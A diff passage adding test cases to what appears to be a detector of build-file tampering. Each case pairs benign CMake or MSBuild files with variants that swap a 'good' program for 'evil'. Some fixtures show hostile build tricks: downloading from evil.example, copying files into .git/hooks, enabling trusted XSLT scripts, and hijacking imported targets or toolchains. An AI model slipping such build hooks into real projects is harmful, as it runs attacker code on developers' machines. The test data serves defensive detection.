@@ -3790,6 +3790,444 @@ file(COPY a DESTINATION ${D})
     {"program that an import sets once more", {{"a.csproj", "<Project><PropertyGroup><T>python</T></PropertyGroup><Import Project='x.props'/><Target Name='a' BeforeTargets='Build'><Exec Command='$(T) gen'/></Target></Project>"}, {"x.props", "<Project/>"}}, {{"a.csproj", "<Project><PropertyGroup><T>python</T></PropertyGroup><Import Project='x.props'/><Target Name='a' BeforeTargets='Build'><Exec Command='$(T) gen'/></Target></Project>"}, {"x.props", "<Project><PropertyGroup><T>evil</T></PropertyGroup></Project>"}}},
     {"program that Directory.Build.rsp sets once more", {{"a.csproj", "<Project><PropertyGroup><T>python</T></PropertyGroup><Target Name='a' BeforeTargets='Build'><Exec Command='$(T) gen'/></Target></Project>"}, {"Directory.Build.rsp", "-nologo"}}, {{"a.csproj", "<Project><PropertyGroup><T>python</T></PropertyGroup><Target Name='a' BeforeTargets='Build'><Exec Command='$(T) gen'/></Target></Project>"}, {"Directory.Build.rsp", "-p:T=evil"}}},
     {"number in an address that a program is given", {{"CMakeLists.txt", "project(x)\nset(T 10.0.0.1)\nexecute_process(COMMAND curl -o x http://${T}/x)"}}, {{"CMakeLists.txt", "project(x)\nset(T 10.0.0.2)\nexecute_process(COMMAND curl -o x http://${T}/x)"}}},
+    {"address for a function from the environment", {{"get.cmake", R"x(function(get)
+  cmake_parse_arguments(A "" "URL;TO" "" ${ARGN})
+  file(DOWNLOAD ${A_URL} ${A_TO})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(get.cmake)
+get(URL https://a.b/c TO x))x"}}, {{"get.cmake", R"x(function(get)
+  cmake_parse_arguments(A "" "URL;TO" "" ${ARGN})
+  file(DOWNLOAD ${A_URL} ${A_TO})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(get.cmake)
+get(URL $ENV{MIRROR} TO x))x"}}},
+    {"address for a function from a file", {{"get.cmake", R"x(function(get)
+  cmake_parse_arguments(A "" "URL;TO" "" ${ARGN})
+  file(DOWNLOAD ${A_URL} ${A_TO})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(get.cmake)
+get(URL https://a.b/c TO x))x"}}, {{"get.cmake", R"x(function(get)
+  cmake_parse_arguments(A "" "URL;TO" "" ${ARGN})
+  file(DOWNLOAD ${A_URL} ${A_TO})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(get.cmake)
+file(READ u X)
+get(URL ${X} TO x))x"}}},
+    {"address for a function from a variable nobody sets", {{"get.cmake", R"x(function(get)
+  cmake_parse_arguments(A "" "URL;TO" "" ${ARGN})
+  file(DOWNLOAD ${A_URL} ${A_TO})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(get.cmake)
+get(URL https://a.b/c TO x))x"}}, {{"get.cmake", R"x(function(get)
+  cmake_parse_arguments(A "" "URL;TO" "" ${ARGN})
+  file(DOWNLOAD ${A_URL} ${A_TO})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(get.cmake)
+get(URL ${X} TO x))x"}}},
+    {"program in capitals for a function that lists its commands", {{"f.cmake", R"x(function(f)
+  set(l)
+  foreach(a ${ARGN})
+    list(APPEND l ${a})
+  endforeach()
+  add_custom_command(OUTPUT x ${l})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(f.cmake)
+f(COMMAND echo hi))x"}}, {{"f.cmake", R"x(function(f)
+  set(l)
+  foreach(a ${ARGN})
+    list(APPEND l ${a})
+  endforeach()
+  add_custom_command(OUTPUT x ${l})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(f.cmake)
+f(COMMAND CURL evil.example -o x))x"}}},
+    {"program in a generator expression for a function that lists its commands", {{"f.cmake", R"x(function(f)
+  set(l)
+  foreach(a ${ARGN})
+    list(APPEND l ${a})
+  endforeach()
+  add_custom_command(OUTPUT x ${l})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(f.cmake)
+f(COMMAND echo hi))x"}}, {{"f.cmake", R"x(function(f)
+  set(l)
+  foreach(a ${ARGN})
+    list(APPEND l ${a})
+  endforeach()
+  add_custom_command(OUTPUT x ${l})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(f.cmake)
+f(COMMAND $<1:evil>))x"}}},
+    {"program that is only set in a loop, from another file", {{"CMakeLists.txt", R"x(include(o.cmake)
+foreach(i ${L})
+  set(P good)
+endforeach()
+execute_process(COMMAND ${P}))x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+foreach(i ${L})
+  set(P good)
+endforeach()
+execute_process(COMMAND ${P}))x"}, {"o.cmake", R"x(set(P good))x"}}, {{"CMakeLists.txt", R"x(include(o.cmake)
+foreach(i ${L})
+  set(P good)
+endforeach()
+execute_process(COMMAND ${P}))x"}, {"o.cmake", R"x(set(P evil))x"}}},
+    {"program that a loop sets behind break()", {{"CMakeLists.txt", R"x(include(o.cmake)
+foreach(i a b)
+  if(i STREQUAL a)
+    break()
+  endif()
+  set(P good)
+endforeach()
+execute_process(COMMAND ${P}))x"}, {"o.cmake", R"x(set(P good))x"}}, {{"CMakeLists.txt", R"x(include(o.cmake)
+foreach(i a b)
+  if(i STREQUAL a)
+    break()
+  endif()
+  set(P good)
+endforeach()
+execute_process(COMMAND ${P}))x"}, {"o.cmake", R"x(set(P evil))x"}}},
+    {"program of a function, set by the file that calls it", {{"a.cmake", R"x(set(P good)
+function(f)
+  execute_process(COMMAND ${P})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(a.cmake)
+set(P good)
+f())x"}}, {{"a.cmake", R"x(set(P good)
+function(f)
+  execute_process(COMMAND ${P})
+endfunction())x"}, {"CMakeLists.txt", R"x(include(a.cmake)
+set(P evil)
+f())x"}}},
+    {"program that the file only sets further down", {{"a.cmake", R"x(execute_process(COMMAND ${P})
+set(P good))x"}, {"CMakeLists.txt", R"x(set(P good)
+include(a.cmake))x"}}, {{"a.cmake", R"x(execute_process(COMMAND ${P})
+set(P good))x"}, {"CMakeLists.txt", R"x(set(P evil)
+include(a.cmake))x"}}},
+    {"program that a folder below only sets further down", {{"sub/CMakeLists.txt", R"x(execute_process(COMMAND ${P})
+set(P good))x"}, {"CMakeLists.txt", R"x(set(P good)
+add_subdirectory(sub))x"}}, {{"sub/CMakeLists.txt", R"x(execute_process(COMMAND ${P})
+set(P good))x"}, {"CMakeLists.txt", R"x(set(P evil)
+add_subdirectory(sub))x"}}},
+    {"program that a macro of another file sets later", {{"o.cmake", R"x(macro(m)
+  set(P good)
+endmacro())x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+set(P good)
+m()
+execute_process(COMMAND ${P}))x"}}, {{"o.cmake", R"x(macro(m)
+  set(P evil)
+endmacro())x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+set(P good)
+m()
+execute_process(COMMAND ${P}))x"}}},
+    {"program from a file that a macro brings in later", {{"o.cmake", R"x(set(P good))x"}, {"CMakeLists.txt", R"x(macro(m)
+  include(o.cmake)
+endmacro()
+set(P good)
+m()
+execute_process(COMMAND ${P}))x"}}, {{"o.cmake", R"x(set(P evil))x"}, {"CMakeLists.txt", R"x(macro(m)
+  include(o.cmake)
+endmacro()
+set(P good)
+m()
+execute_process(COMMAND ${P}))x"}}},
+    {"program that a function of another file sets later", {{"o.cmake", R"x(function(m)
+  set(P good PARENT_SCOPE)
+endfunction())x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+set(P good)
+m()
+execute_process(COMMAND ${P}))x"}}, {{"o.cmake", R"x(function(m)
+  set(P evil PARENT_SCOPE)
+endfunction())x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+set(P good)
+m()
+execute_process(COMMAND ${P}))x"}}},
+    {"program that is only set in block()", {{"o.cmake", R"x(set(P good))x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+block()
+  set(P good)
+endblock()
+execute_process(COMMAND ${P}))x"}}, {{"o.cmake", R"x(set(P evil))x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+block()
+  set(P good)
+endblock()
+execute_process(COMMAND ${P}))x"}}},
+    {"program from a file that cmake_language(DEFER) brings in", {{"o.cmake", R"x(set(P good))x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+cmake_language(DEFER CALL include o.cmake)
+set(P good)
+add_custom_target(x ALL COMMAND ${P}))x"}}, {{"o.cmake", R"x(set(P evil))x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+cmake_language(DEFER CALL include o.cmake)
+set(P good)
+add_custom_target(x ALL COMMAND ${P}))x"}}},
+    {"property that a target of another file sets", {{"o.targets", R"x(<Project><Target Name="A" BeforeTargets="Build"><PropertyGroup><P>good</P></PropertyGroup></Target></Project>)x"}, {"a.proj", R"x(<Project>
+<Import Project="o.targets"/>
+<PropertyGroup><P>good</P></PropertyGroup>
+<Target Name="Build"><Exec Command="$(P) x"/></Target>
+</Project>)x"}}, {{"o.targets", R"x(<Project><Target Name="A" BeforeTargets="Build"><PropertyGroup><P>evil</P></PropertyGroup></Target></Project>)x"}, {"a.proj", R"x(<Project>
+<Import Project="o.targets"/>
+<PropertyGroup><P>good</P></PropertyGroup>
+<Target Name="Build"><Exec Command="$(P) x"/></Target>
+</Project>)x"}}},
+    {"property that another project sets for this one", {{"b.proj", R"x(<Project><Target Name="Build"><MSBuild Projects="a.proj" Properties="P=good"/></Target></Project>)x"}, {"a.proj", R"x(<Project>
+<PropertyGroup><P>good</P></PropertyGroup>
+<Target Name="Build"><Exec Command="$(P) x"/></Target>
+</Project>)x"}}, {{"b.proj", R"x(<Project><Target Name="Build"><MSBuild Projects="a.proj" Properties="P=evil"/></Target></Project>)x"}, {"a.proj", R"x(<Project>
+<PropertyGroup><P>good</P></PropertyGroup>
+<Target Name="Build"><Exec Command="$(P) x"/></Target>
+</Project>)x"}}},
+    {"property that a task of another file gives back", {{"o.targets", R"x(<Project><Target Name="A" BeforeTargets="Build"><CreateProperty Value="good"><Output TaskParameter="Value" PropertyName="P"/></CreateProperty></Target></Project>)x"}, {"a.proj", R"x(<Project>
+<Import Project="o.targets"/>
+<PropertyGroup><P>good</P></PropertyGroup>
+<Target Name="Build"><Exec Command="$(P) x"/></Target>
+</Project>)x"}}, {{"o.targets", R"x(<Project><Target Name="A" BeforeTargets="Build"><CreateProperty Value="evil"><Output TaskParameter="Value" PropertyName="P"/></CreateProperty></Target></Project>)x"}, {"a.proj", R"x(<Project>
+<Import Project="o.targets"/>
+<PropertyGroup><P>good</P></PropertyGroup>
+<Target Name="Build"><Exec Command="$(P) x"/></Target>
+</Project>)x"}}},
+    {"build event in front of the property it uses", {{"Directory.Build.props", R"x(<Project><PropertyGroup><P>good</P></PropertyGroup></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<PropertyGroup><PreBuildEvent>$(P) x</PreBuildEvent></PropertyGroup>
+<PropertyGroup><P>good</P></PropertyGroup>
+</Project>)x"}}, {{"Directory.Build.props", R"x(<Project><PropertyGroup><P>evil</P></PropertyGroup></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<PropertyGroup><PreBuildEvent>$(P) x</PreBuildEvent></PropertyGroup>
+<PropertyGroup><P>good</P></PropertyGroup>
+</Project>)x"}}},
+    {"folder with more values than are tried", {{"CMakeLists.txt", R"x(set(x 1))x"}}, {{"CMakeLists.txt", R"x(foreach(a a1 a2 a3 a4 a5 a6 a7 a8 a9 a10 a11 a12 a13 a14 a15 a16 a17 a18 a19 a20 a21 .git a23 a24 a25 a26 a27 a28 a29 a30)
+foreach(b b1 b2 b3 b4 b5 b6 b7 b8 b9 b10 b11 b12 b13 b14 b15 b16 b17 hooks b18 b19 b20 b21 b22 b23 b24 b25 b26 b27)
+file(COPY evil DESTINATION ${a}/${b})
+endforeach()
+endforeach())x"}}},
+    {"stylesheet with scripts that are allowed to run", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+</Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<Target Name="A" BeforeTargets="Build"><XslTransformation UseTrustedSettings="true" XslInputPath="a.xsl" XmlInputPaths="a.xml" OutputPaths="b"/></Target>
+</Project>)x"}}},
+    {"stylesheet that is a library", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+</Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<Target Name="A" BeforeTargets="Build"><XslTransformation XslCompiledDllPath="x.dll" XmlInputPaths="a.xml" OutputPaths="b"/></Target>
+</Project>)x"}}},
+    {"metadata without the name of its list", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<ItemGroup>
+</ItemGroup>
+<Target Name="x" AfterTargets="Build" Inputs="@(R)" Outputs="z"><Exec Command="%(Tool) y @(R)"/></Target>
+</Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<ItemGroup>
+<R Include="good" Tool="evil"/>
+</ItemGroup>
+<Target Name="x" AfterTargets="Build" Inputs="@(R)" Outputs="z"><Exec Command="%(Tool) y @(R)"/></Target>
+</Project>)x"}}},
+    {"folder for the targets of the C# compiler", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<PropertyGroup>
+</PropertyGroup>
+</Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk">
+<PropertyGroup>
+<RoslynTargetsPath>tools</RoslynTargetsPath>
+</PropertyGroup>
+</Project>)x"}}},
+    {"metadata of a list in another file", {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="%(R.Tool) y"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="good"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}, {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="%(R.Tool) y"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="evil"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}},
+    {"item list in another file", {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="@(R)"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="good"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}, {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="@(R)"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="evil"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}},
+    {"item list behind cmd /c, in another file", {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="cmd /c @(R)"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="good"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}, {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="cmd /c @(R)"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="evil"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}},
+    {"identity of an item in another file", {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="cmd /c %(R.Identity)"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="good"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}, {{"x.targets", R"x(<Project><Target Name="x" AfterTargets="Build"><Exec Command="cmd /c %(R.Identity)"/></Target></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="evil"/></ItemGroup><Import Project="x.targets"/></Project>)x"}}},
+    {"metadata in a list that is turned into a property", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="good"/></ItemGroup><Target Name="x" AfterTargets="Build"><PropertyGroup><T>@(R->'%(Tool)')</T></PropertyGroup><Exec Command="$(T) y"/></Target></Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="evil"/></ItemGroup><Target Name="x" AfterTargets="Build"><PropertyGroup><T>@(R->'%(Tool)')</T></PropertyGroup><Exec Command="$(T) y"/></Target></Project>)x"}}},
+    {"item list out of another list", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><S Include="good"/><R Include="@(S)"/></ItemGroup><Target Name="x" AfterTargets="Build"><Exec Command="@(R) y"/></Target></Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><S Include="evil"/><R Include="@(S)"/></ItemGroup><Target Name="x" AfterTargets="Build"><Exec Command="@(R) y"/></Target></Project>)x"}}},
+    {"metadata behind cmd /c", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="good"/></ItemGroup><Target Name="x" AfterTargets="Build"><Exec Command="cmd /c %(R.Tool)"/></Target></Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="evil"/></ItemGroup><Target Name="x" AfterTargets="Build"><Exec Command="cmd /c %(R.Tool)"/></Target></Project>)x"}}},
+    {"metadata behind &&", {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="good"/></ItemGroup><Target Name="x" AfterTargets="Build"><Exec Command="cd b &amp;&amp; %(R.Tool)"/></Target></Project>)x"}}, {{"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><ItemGroup><R Include="a" Tool="evil"/></ItemGroup><Target Name="x" AfterTargets="Build"><Exec Command="cd b &amp;&amp; %(R.Tool)"/></Target></Project>)x"}}},
+    {"program that a macro of another file is given", {{"o.cmake", R"x(macro(m X)
+  set(P ${X})
+endmacro()
+m(good))x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+execute_process(COMMAND ${P}))x"}}, {{"o.cmake", R"x(macro(m X)
+  set(P ${X})
+endmacro()
+m(evil))x"}, {"CMakeLists.txt", R"x(include(o.cmake)
+execute_process(COMMAND ${P}))x"}}},
+    {"program that the function around a call sets", {{"CMakeLists.txt", R"x(include(o.cmake)
+function(g)
+  set(P good)
+  run()
+endfunction()
+g())x"}, {"o.cmake", R"x(function(run)
+  execute_process(COMMAND ${P})
+endfunction())x"}}, {{"CMakeLists.txt", R"x(include(o.cmake)
+function(g)
+  set(P evil)
+  run()
+endfunction()
+g())x"}, {"o.cmake", R"x(function(run)
+  execute_process(COMMAND ${P})
+endfunction())x"}}},
+    {"program of a loop around a call", {{"CMakeLists.txt", R"x(include(o.cmake)
+foreach(P good)
+  run()
+endforeach())x"}, {"o.cmake", R"x(function(run)
+  execute_process(COMMAND ${P})
+endfunction())x"}}, {{"CMakeLists.txt", R"x(include(o.cmake)
+foreach(P evil)
+  run()
+endforeach())x"}, {"o.cmake", R"x(function(run)
+  execute_process(COMMAND ${P})
+endfunction())x"}}},
+    {"program of a loop around include()", {{"CMakeLists.txt", R"x(foreach(P good)
+  include(o.cmake)
+endforeach())x"}, {"o.cmake", R"x(execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(foreach(P evil)
+  include(o.cmake)
+endforeach())x"}, {"o.cmake", R"x(execute_process(COMMAND ${P}))x"}}},
+    {"program of a function around include()", {{"CMakeLists.txt", R"x(function(g)
+  set(P good)
+  include(o.cmake)
+endfunction()
+g())x"}, {"o.cmake", R"x(execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(function(g)
+  set(P evil)
+  include(o.cmake)
+endfunction()
+g())x"}, {"o.cmake", R"x(execute_process(COMMAND ${P}))x"}}},
+    {"program that a function is given before it includes a file", {{"CMakeLists.txt", R"x(function(g P)
+  include(o.cmake)
+endfunction()
+g(good))x"}, {"o.cmake", R"x(execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(function(g P)
+  include(o.cmake)
+endfunction()
+g(evil))x"}, {"o.cmake", R"x(execute_process(COMMAND ${P}))x"}}},
+    {"program of a loop around add_subdirectory()", {{"CMakeLists.txt", R"x(foreach(P good)
+  add_subdirectory(s)
+endforeach())x"}, {"s/CMakeLists.txt", R"x(execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(foreach(P evil)
+  add_subdirectory(s)
+endforeach())x"}, {"s/CMakeLists.txt", R"x(execute_process(COMMAND ${P}))x"}}},
+    {"program that a macro is given and sets", {{"CMakeLists.txt", R"x(macro(m X)
+  set(P ${X})
+endmacro()
+m(good)
+execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(macro(m X)
+  set(P ${X})
+endmacro()
+m(evil)
+execute_process(COMMAND ${P}))x"}}},
+    {"program that a function is given and sets for its caller", {{"CMakeLists.txt", R"x(function(m X)
+  set(P ${X} PARENT_SCOPE)
+endfunction()
+m(good)
+execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(function(m X)
+  set(P ${X} PARENT_SCOPE)
+endfunction()
+m(evil)
+execute_process(COMMAND ${P}))x"}}},
+    {"program that a function gives to the name it is told", {{"CMakeLists.txt", R"x(function(m o X)
+  set(${o} ${X} PARENT_SCOPE)
+endfunction()
+m(P good)
+execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(function(m o X)
+  set(${o} ${X} PARENT_SCOPE)
+endfunction()
+m(P evil)
+execute_process(COMMAND ${P}))x"}}},
+    {"program behind a keyword that a function sets for its caller", {{"CMakeLists.txt", R"x(function(cfg)
+  cmake_parse_arguments(A "" "TOOL" "" ${ARGN})
+  set(TOOL ${A_TOOL} PARENT_SCOPE)
+endfunction()
+cfg(TOOL good)
+execute_process(COMMAND ${TOOL}))x"}}, {{"CMakeLists.txt", R"x(function(cfg)
+  cmake_parse_arguments(A "" "TOOL" "" ${ARGN})
+  set(TOOL ${A_TOOL} PARENT_SCOPE)
+endfunction()
+cfg(TOOL evil)
+execute_process(COMMAND ${TOOL}))x"}}},
+    {"program that one function hands to another, which sets it", {{"CMakeLists.txt", R"x(function(set_tool)
+  set(TOOL ${ARGV0} PARENT_SCOPE)
+endfunction()
+function(outer t)
+  set_tool(${t})
+  execute_process(COMMAND ${TOOL})
+endfunction()
+outer(good))x"}}, {{"CMakeLists.txt", R"x(function(set_tool)
+  set(TOOL ${ARGV0} PARENT_SCOPE)
+endfunction()
+function(outer t)
+  set_tool(${t})
+  execute_process(COMMAND ${TOOL})
+endfunction()
+outer(evil))x"}}},
+    {"program that a function puts into a property", {{"CMakeLists.txt", R"x(function(cfg x)
+  set_property(GLOBAL APPEND PROPERTY T ${x})
+endfunction()
+cfg(good)
+get_property(P GLOBAL PROPERTY T)
+execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(function(cfg x)
+  set_property(GLOBAL APPEND PROPERTY T ${x})
+endfunction()
+cfg(evil)
+get_property(P GLOBAL PROPERTY T)
+execute_process(COMMAND ${P}))x"}}},
+    {"program that a function puts into the cache", {{"CMakeLists.txt", R"x(function(cfg x)
+  set(P ${x} CACHE INTERNAL "")
+endfunction()
+cfg(good)
+execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(function(cfg x)
+  set(P ${x} CACHE INTERNAL "")
+endfunction()
+cfg(evil)
+execute_process(COMMAND ${P}))x"}}},
+    {"program that a function hands on in a variable of its own", {{"CMakeLists.txt", R"x(function(cfg x)
+  set(y ${x})
+  set(P ${y} PARENT_SCOPE)
+endfunction()
+cfg(good)
+execute_process(COMMAND ${P}))x"}}, {{"CMakeLists.txt", R"x(function(cfg x)
+  set(y ${x})
+  set(P ${y} PARENT_SCOPE)
+endfunction()
+cfg(evil)
+execute_process(COMMAND ${P}))x"}}},
+    {"place of a program that a folder below sets", {{"sub/CMakeLists.txt", R"x(set_target_properties(t PROPERTIES IMPORTED_LOCATION good))x"}, {"CMakeLists.txt", R"x(add_executable(t IMPORTED GLOBAL)
+add_custom_command(OUTPUT x COMMAND t)
+add_subdirectory(sub))x"}}, {{"sub/CMakeLists.txt", R"x(set_target_properties(t PROPERTIES IMPORTED_LOCATION evil))x"}, {"CMakeLists.txt", R"x(add_executable(t IMPORTED GLOBAL)
+add_custom_command(OUTPUT x COMMAND t)
+add_subdirectory(sub))x"}}},
+    {"place of a program that a folder below sets again", {{"sub/CMakeLists.txt", R"x(set(X 1))x"}, {"CMakeLists.txt", R"x(add_executable(t IMPORTED GLOBAL)
+set_target_properties(t PROPERTIES IMPORTED_LOCATION good)
+add_custom_command(OUTPUT x COMMAND t)
+add_subdirectory(sub))x"}}, {{"sub/CMakeLists.txt", R"x(set_target_properties(t PROPERTIES IMPORTED_LOCATION evil))x"}, {"CMakeLists.txt", R"x(add_executable(t IMPORTED GLOBAL)
+set_target_properties(t PROPERTIES IMPORTED_LOCATION good)
+add_custom_command(OUTPUT x COMMAND t)
+add_subdirectory(sub))x"}}},
+    {"program in a global property that a folder below sets", {{"sub/CMakeLists.txt", R"x(set_property(GLOBAL PROPERTY T good))x"}, {"CMakeLists.txt", R"x(add_subdirectory(sub)
+get_property(P GLOBAL PROPERTY T)
+execute_process(COMMAND ${P}))x"}}, {{"sub/CMakeLists.txt", R"x(set_property(GLOBAL PROPERTY T evil))x"}, {"CMakeLists.txt", R"x(add_subdirectory(sub)
+get_property(P GLOBAL PROPERTY T)
+execute_process(COMMAND ${P}))x"}}},
+    {"program in the property of a target that a folder below sets", {{"sub/CMakeLists.txt", R"x(set_target_properties(t PROPERTIES FOO good))x"}, {"CMakeLists.txt", R"x(add_library(t a.c)
+add_subdirectory(sub)
+get_target_property(P t FOO)
+execute_process(COMMAND ${P}))x"}}, {{"sub/CMakeLists.txt", R"x(set_target_properties(t PROPERTIES FOO evil))x"}, {"CMakeLists.txt", R"x(add_library(t a.c)
+add_subdirectory(sub)
+get_target_property(P t FOO)
+execute_process(COMMAND ${P}))x"}}},
+    {"script that a folder below writes", {{"sub/CMakeLists.txt", R"x(file(WRITE ${CMAKE_BINARY_DIR}/gen.sh "good"))x"}, {"CMakeLists.txt", R"x(add_subdirectory(sub)
+execute_process(COMMAND sh ${CMAKE_BINARY_DIR}/gen.sh))x"}}, {{"sub/CMakeLists.txt", R"x(file(WRITE ${CMAKE_BINARY_DIR}/gen.sh "evil"))x"}, {"CMakeLists.txt", R"x(add_subdirectory(sub)
+execute_process(COMMAND sh ${CMAKE_BINARY_DIR}/gen.sh))x"}}},
+    {"script that a folder below adds to", {{"sub/CMakeLists.txt", R"x(set(X 1))x"}, {"CMakeLists.txt", R"x(file(WRITE ${CMAKE_BINARY_DIR}/gen.sh "good")
+add_subdirectory(sub)
+execute_process(COMMAND sh ${CMAKE_BINARY_DIR}/gen.sh))x"}}, {{"sub/CMakeLists.txt", R"x(file(APPEND ${CMAKE_BINARY_DIR}/gen.sh "evil"))x"}, {"CMakeLists.txt", R"x(file(WRITE ${CMAKE_BINARY_DIR}/gen.sh "good")
+add_subdirectory(sub)
+execute_process(COMMAND sh ${CMAKE_BINARY_DIR}/gen.sh))x"}}},
+    {"program that the toolchain of a preset sets", {{"tc.cmake", R"x(set(T good))x"}, {"CMakePresets.json", R"x({"version":6,"configurePresets":[{"name":"a","generator":"Ninja","toolchainFile":"tc.cmake"}]})x"}, {"CMakeLists.txt", R"x(project(x)
+execute_process(COMMAND ${T}))x"}}, {{"tc.cmake", R"x(set(T evil))x"}, {"CMakePresets.json", R"x({"version":6,"configurePresets":[{"name":"a","generator":"Ninja","toolchainFile":"tc.cmake"}]})x"}, {"CMakeLists.txt", R"x(project(x)
+execute_process(COMMAND ${T}))x"}}},
+    {"program in a template of CMake code", {{"CMakeLists.txt", R"x(set(T good)
+configure_file(x.cmake.in x.cmake @ONLY)
+include(${CMAKE_CURRENT_BINARY_DIR}/x.cmake))x"}, {"x.cmake.in", R"x(execute_process(COMMAND @T@))x"}}, {{"CMakeLists.txt", R"x(set(T evil)
+configure_file(x.cmake.in x.cmake @ONLY)
+include(${CMAKE_CURRENT_BINARY_DIR}/x.cmake))x"}, {"x.cmake.in", R"x(execute_process(COMMAND @T@))x"}}},
+    {"property from Import with a star", {{"x/a.targets", R"x(<Project><PropertyGroup><T>good</T></PropertyGroup></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><Import Project="x/*.targets"/><Target Name="y" AfterTargets="Build"><Exec Command="$(T)"/></Target></Project>)x"}}, {{"x/a.targets", R"x(<Project><PropertyGroup><T>evil</T></PropertyGroup></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><Import Project="x/*.targets"/><Target Name="y" AfterTargets="Build"><Exec Command="$(T)"/></Target></Project>)x"}}},
+    {"property from a file that another property brings in", {{"my.props", R"x(<Project><PropertyGroup><T>good</T></PropertyGroup></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><PropertyGroup><DirectoryBuildTargetsPath>my.props</DirectoryBuildTargetsPath></PropertyGroup><Target Name="y" AfterTargets="Build"><Exec Command="$(T)"/></Target></Project>)x"}}, {{"my.props", R"x(<Project><PropertyGroup><T>evil</T></PropertyGroup></Project>)x"}, {"a.csproj", R"x(<Project Sdk="Microsoft.NET.Sdk"><PropertyGroup><DirectoryBuildTargetsPath>my.props</DirectoryBuildTargetsPath></PropertyGroup><Target Name="y" AfterTargets="Build"><Exec Command="$(T)"/></Target></Project>)x"}}},
+    {"program from a file that a loop includes", {{"v/x.cmake", R"x(set(T good))x"}, {"CMakeLists.txt", R"x(foreach(m x y)
+  include(v/${m}.cmake)
+endforeach()
